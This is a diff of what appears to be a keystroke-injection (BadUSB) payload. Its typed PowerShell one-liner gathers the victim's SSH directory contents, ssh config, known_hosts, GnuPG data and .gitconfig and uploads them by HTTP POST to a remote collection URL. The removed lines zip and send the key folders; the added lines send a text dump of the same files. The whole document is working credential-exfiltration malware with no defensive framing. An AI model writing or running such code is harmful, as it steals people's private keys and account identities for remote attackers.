@@ -15,10 +15,13 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\k';if(Test-Path
-STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;foreach($i in
-STRING  @("$env:USERPROFILE\.ssh","$env:APPDATA\gnupg","$env:USERPROFILE\.gitconfig")){if(Test-Path
-STRING  $i){Copy-Item $i ($o+'\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};Compress-Archive -Path
-STRING  (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\k.zip') -Force;UD
-STRING  ($env:TEMP+'\k.zip') 'ssh-keys'"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\k.txt';'=== kunci
+STRING  ditemui ==='|Out-File $o -Encoding utf8;$ss=$env:USERPROFILE+'\.ssh';if(Test-Path
+STRING  $ss){Get-ChildItem $ss -Force -EA 0|%{$_.Name+' | '+$_.Length+' bait |
+STRING  '+$_.LastWriteTime|Out-File $o -Append -Encoding utf8};foreach($f in
+STRING  'config','known_hosts'){$p=$ss+'\'+$f;if(Test-Path $p){'--- '+$f+' ---'|Out-File $o -Append
+STRING  -Encoding utf8;Get-Content $p -EA 0|Out-File $o -Append -Encoding utf8}}}'=== gitconfig
+STRING  ==='|Out-File $o -Append -Encoding utf8;if(Test-Path
+STRING  "$env:USERPROFILE\.gitconfig"){Get-Content "$env:USERPROFILE\.gitconfig"|Out-File $o -Append
+STRING  -Encoding utf8}UD $o 'ssh-keys-text'"
 ENTER
